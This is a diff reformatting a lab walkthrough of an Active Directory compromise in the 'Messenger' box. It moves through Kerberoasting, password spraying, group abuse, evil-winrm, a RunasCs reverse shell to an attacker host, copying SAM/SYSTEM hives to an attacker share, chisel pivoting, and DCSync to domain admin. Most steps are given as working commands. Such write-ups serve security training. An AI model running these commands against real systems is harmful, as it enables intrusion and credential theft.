@@ -1,8 +1,22 @@
-# Enumeration
+---
+description: OSCP-LK2
+tags:
+  - active-directory
+  - chisel
+  - kerberoasting
+  - generic-write
+  - dcsync
+---
 
-# Rustscan
+# Messenger
 
-## **DC01**
+{% embed url="https://www.hacksmarter.org/courses/ff745240-1b1d-46fe-996a-0a567474fd15/take" %}
+
+## Enumeration
+
+## Rustscan
+
+### **DC01**
 
 ```
 rustscan -a 10.1.245.129 -- -sCV
@@ -186,7 +200,7 @@ Host script results:
 |_    Message signing enabled and required
 ```
 
-## **FILESRV01**
+### **FILESRV01**
 
 ```
 rustscan -a 10.1.164.121 -- -sCV
@@ -323,7 +337,7 @@ Host script results:
 |_clock-skew: mean: -2s, deviation: 0s, median: -2s
 ```
 
-## **MSGSRV01**
+### **MSGSRV01**
 
 ```
 rustscan -a 10.1.242.195 -- -sCV
@@ -450,9 +464,9 @@ Host script results:
 |_  start_date: N/A
 ```
 
-# Kerberos
+## Kerberos
 
-## Kerberoasting
+### Kerberoasting
 
 ```
 impacket-GetUserSPNs sern.local/kyoma:'FutureGadget17' -dc-ip 10.1.245.129 -request
@@ -470,7 +484,7 @@ LegacyBackup/sern.local  svc_backup            2026-10-07 20:00:57.038014  2026-
 $krb5tgs$23$*svc_backup$SERN.LOCAL$sern.local/svc_backup*<REDACTED>
 ```
 
-### Cracking
+#### Cracking
 
 ```
 hashcat krb.hash -m 13100 /usr/share/wordlists/rockyou.txt
@@ -552,7 +566,7 @@ Started: Sun Dec 20 22:46:39 2026
 Stopped: Sun Dec 20 22:46:47 2026
 ```
 
-# Bloodhound
+## Bloodhound
 
 ```
 nxc ldap 10.1.245.129 -u svc_backup -p 'ibm.2000' --bloodhound -c all -d sern.local --dns-server 10.1.245.129
@@ -568,14 +582,14 @@ LDAP        10.1.245.129    389    DC01             Done in 2M 4S
 LDAP        10.1.245.129    389    DC01             Compressing output into /root/.nxc/logs/DC01_10.1.245.129_2026-12-20_230123_bloodhound.zip
 ```
 
-# Access as nae
+## Access as nae
 
-- We see the outbound control list for the user `svc_backup`
+* We see the outbound control list for the user `svc_backup`
 
-![svc_backup hash addself,genewrite perms on the group file management](Messenger/image.png)
+![svc\_backup hash addself,genewrite perms on the group file management](<../.gitbook/assets/image (13).png>)
 
-- We see that we add ourself to the group `file management`
-- I used `pth-net` to add `svc_backup` to `file management`
+* We see that we add ourself to the group `file management`
+* I used `pth-net` to add `svc_backup` to `file management`
 
 ```
 pth-net rpc group addmem "FILE MANAGEMENT" "svc_backup" -U 'sern.local/svc_backup%<REDACTED>' -S 10.1.245.129
@@ -605,17 +619,17 @@ do_connect: Connection to 10.1.164.121 failed (Error NT_STATUS_RESOURCE_NAME_NOT
 Unable to connect with SMB1 -- no workgroup available
 ```
 
-- We find two new shares which we can access `DEV` , `HR`
+* We find two new shares which we can access `DEV` , `HR`
 
 > I did enumerate `C$` share before but not able to find anything
-> 
-- I have downloaded everything from those two shares
-- I ran grep to find `passwords`
 
-![grep on downloaded smb files](Messenger/image%201.png)
+* I have downloaded everything from those two shares
+* I ran grep to find `passwords`
 
-- I found a new cred
-- I make a `users` file to spray the password
+![grep on downloaded smb files](<../.gitbook/assets/image 1 (12).png>)
+
+* I found a new cred
+* I make a `users` file to spray the password
 
 ```
 nxc smb 10.1.245.129 -u svc_backup -p <REDACTED> --users-export users.txt
@@ -656,7 +670,7 @@ SMB         10.1.245.129    445    DC01             [-] sern.local\svc_backup:<R
 
 ```
 
-- I sprayed the creds on all machine and on all services
+* I sprayed the creds on all machine and on all services
 
 ```
 nxs machines_ip.txt -u nae -p <REDACTED>
@@ -700,7 +714,7 @@ nxs v0.4.7 machines_ip.txt (3 targets) · probe: 3/3 reachable
   Scanning protocols ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━ 100% 0:00:59 · 0:00:00
 ```
 
-- We see that we have `winrm` access to `FILESRV01`
+* We see that we have `winrm` access to `FILESRV01`
 
 ```
 evil-winrm -i 10.1.164.121 -u nae -p <REDACTED>
@@ -717,16 +731,16 @@ Info: Connection successful
 *Evil-WinRM* PS C:\Users\nae\Documents>
 ```
 
-# Shell as svc_backup on FILESRV01
+## Shell as svc\_backup on FILESRV01
 
-- I download `RunasCs.exe` from my attacker system to a temp directory in `FILESRV01`
+* I download `RunasCs.exe` from my attacker system to a temp directory in `FILESRV01`
 
 ```
 *Evil-WinRM* PS C:\Users\nae\Documents> cd $env:TEMP
 *Evil-WinRM* PS C:\Users\nae\AppData\Local\Temp> curl http://10.200.146.122:1111/RunasCs.exe -o RunasCs.exe
 ```
 
-- I use that `RunasCs.exe` to get shell as `svc_backup`
+* I use that `RunasCs.exe` to get shell as `svc_backup`
 
 ```
 cmd /c "RunasCs.exe svc_backup <REDACTED> cmd.exe -b -r 10.200.146.122:8888"
@@ -740,7 +754,7 @@ cmd /c "RunasCs.exe svc_backup <REDACTED> cmd.exe -b -r 10.200.146.122:8888"
 [+] Async process 'C:\Windows\system32\cmd.exe' with pid 72 created in background.
 ```
 
-- I get shell as `svc_backup` in penelope
+* I get shell as `svc_backup` in penelope
 
 ```
 └─# penelope -p 8888
@@ -755,11 +769,12 @@ whoami
 sern\svc_backup
 ```
 
-- We see that we have `SeBackupPrivilege` and `SeRestorePrivilege` privilage but those are disabled
-- We use the following to script to enable every privilege
+* We see that we have `SeBackupPrivilege` and `SeRestorePrivilege` privilage but those are disabled
+* We use the following to script to enable every privilege
 
 [Adjusting Token Privileges in PowerShell](https://www.leeholmes.com/adjusting-token-privileges-in-powershell/)
 
+{% code title="EnableAllTokenPrivs.ps1 " lineNumbers="true" expandable="true" %}
 ```powershell
 $definition = @'
 using System;
@@ -828,6 +843,7 @@ namespace Set_TokenPermission
 $type = Add-Type $definition -PassThru
 $type[0]::EnablePrivilege() 2>&1
 ```
+{% endcode %}
 
 ```
 PS C:\Users\svc_backup\Desktop> ./EnableAllTokenPrivs.ps1
@@ -860,11 +876,11 @@ SERN\svc_backup
 The command completed successfully.
 ```
 
-- Since we are also part of `Backup Operators` group we could dump `SAM,SYSTEM,SECURITY`
-- Now i got so many problems in getting `SAM` and `SYSTEM` from the target machine to mine
-- `impacket-reg` would only get me `SAM` but gives me errors for `SYSTEM`
-- nxc `backup_operator` module didn’t work too
-- At the end i used `smb` to transfer
+* Since we are also part of `Backup Operators` group we could dump `SAM,SYSTEM,SECURITY`
+* Now i got so many problems in getting `SAM` and `SYSTEM` from the target machine to mine
+* `impacket-reg` would only get me `SAM` but gives me errors for `SYSTEM`
+* nxc `backup_operator` module didn’t work too
+* At the end i used `smb` to transfer
 
 ```
 C:\Users\svc_backup\Desktop>reg save HKLM\SAM SAM
@@ -890,13 +906,13 @@ copy SYSTEM \\10.200.146.122\share\SYSTEM
         1 file(s) copied.
 ```
 
-- I ran `impacket-secretsdump` to get account hashes of the system
+* I ran `impacket-secretsdump` to get account hashes of the system
 
-![secretsdump against local sam and system](Messenger/image%202.png)
+![secretsdump against local sam and system](<../.gitbook/assets/image 2 (11).png>)
 
-# Shell as moeka on MSGRV01
+## Shell as moeka on MSGRV01
 
-- Using the hash of `moeka` from the `secretsdump` i connected to `MSGRV01` using `winrm`
+* Using the hash of `moeka` from the `secretsdump` i connected to `MSGRV01` using `winrm`
 
 ```
 evil-winrm -i 10.1.242.195 -u moeka -H <REDACTED>
@@ -913,7 +929,7 @@ Info: Establishing connection to remote endpoint
 Info: Connection successful
 ```
 
-- I found a `reminders.xls` file while searching for files on system
+* I found a `reminders.xls` file while searching for files on system
 
 ```
 *Evil-WinRM* PS C:\Users\moeka\Documents> cd ..
@@ -944,7 +960,7 @@ C:.
 +---Videos
 ```
 
-- I downloaded the file using `evil-winrrm`
+* I downloaded the file using `evil-winrrm`
 
 ```
 *Evil-WinRM* PS C:\Users\moeka\Desktop> download reminders.xls
@@ -954,11 +970,11 @@ Info: Downloading C:\Users\moeka\Desktop\reminders.xls to reminders.xls
 Info: Download successful!
 ```
 
-- I open the file to find new creds
+* I open the file to find new creds
 
-![contents of reminders.xls](Messenger/image%203.png)
+![contents of reminders.xls](<../.gitbook/assets/image 3 (9).png>)
 
-- I enumerated `program files` directory to find installed applications
+* I enumerated `program files` directory to find installed applications
 
 ```
 *Evil-WinRM* PS C:\Program Files> dir
@@ -983,9 +999,9 @@ d-----          5/8/2021   1:34 AM                WindowsPowerShell
 	
 ```
 
-- `Output Messenger Server` stands out
-- I searched about its ports , I found out it uses multiple ports starting from 14121
-- I ran `netstat -ano` to check the application is running
+* `Output Messenger Server` stands out
+* I searched about its ports , I found out it uses multiple ports starting from 14121
+* I ran `netstat -ano` to check the application is running
 
 ```
 netstat -ano
@@ -1067,8 +1083,8 @@ Active Connections
   UDP    [::]:64126             *:*                                    1148
 ```
 
-- We see that those application ports are on `0.0.0.0` but we don’t find any from `rustscan` scans , maybe firewall is doing something here
-- Now since there is firewall blocking `incoming tarffic` i used `--reverse` in chisel to enstablish pivoting
+* We see that those application ports are on `0.0.0.0` but we don’t find any from `rustscan` scans , maybe firewall is doing something here
+* Now since there is firewall blocking `incoming tarffic` i used `--reverse` in chisel to enstablish pivoting
 
 On `MSGSRV01`
 
@@ -1082,18 +1098,18 @@ On `Attacker Machine`
 └─$ chisel server -p 1234 --reverse --socks5
 ```
 
-- I found a login portal on port `14123` on `MSGSRV01`
+* I found a login portal on port `14123` on `MSGSRV01`
 
-![Login portal of output messenger](Messenger/image%204.png)
+![Login portal of output messenger](<../.gitbook/assets/image 4 (7).png>)
 
-![Chat with HelpDesk](Messenger/image%205.png)
+![Chat with HelpDesk](<../.gitbook/assets/image 5 (7).png>)
 
-- I logged in using creds `moeka` found in `reminders.xls`
-- I found new creds for the user `braun`
+* I logged in using creds `moeka` found in `reminders.xls`
+* I found new creds for the user `braun`
 
-![braun has writedacl perms on sern.local](Messenger/image%206.png)
+![braun has writedacl perms on sern.local](<../.gitbook/assets/image 6 (5).png>)
 
-- We can do `DCsync` using the user `braun`
+* We can do `DCsync` using the user `braun`
 
 ```
 impacket-dacledit -action 'write' -rights 'DCSync' -principal 'braun' -target-dn "DC=sern,DC=local" 'sern.local'/'braun':'<REDACTED>' -dc-ip 10.1.245.129
@@ -1109,17 +1125,17 @@ Impacket v0.13.1 - Copyright Fortra, LLC and its affiliated companies
 [*] DACL modified successfully!
 ```
 
-- I ran `impacket-secretsdump`
+* I ran `impacket-secretsdump`
 
 ```
  impacket-secretsdump sern.local/braun:'<REDACTED>'@10.1.245.129
 ```
 
-![secretsdump against DC01](Messenger/image%207.png)
+![secretsdump against DC01](<../.gitbook/assets/image 7 (3).png>)
 
-# Shell as administrator on DC01
+## Shell as administrator on DC01
 
-- Using the `administrator` hash from the `secretsdump` i got shell using `winrm`
+* Using the `administrator` hash from the `secretsdump` i got shell using `winrm`
 
 ```
 evil-winrm -i 10.1.245.129 -u Administrator -H <REDACTED>
@@ -1135,7 +1151,7 @@ Info: Establishing connection to remote endpoint
 Info: Connection successful
 ```
 
-## root.txt
+### root.txt
 
 ```
 *Evil-WinRM* PS C:\Users\Administrator\Documents> cd ..\Desktop
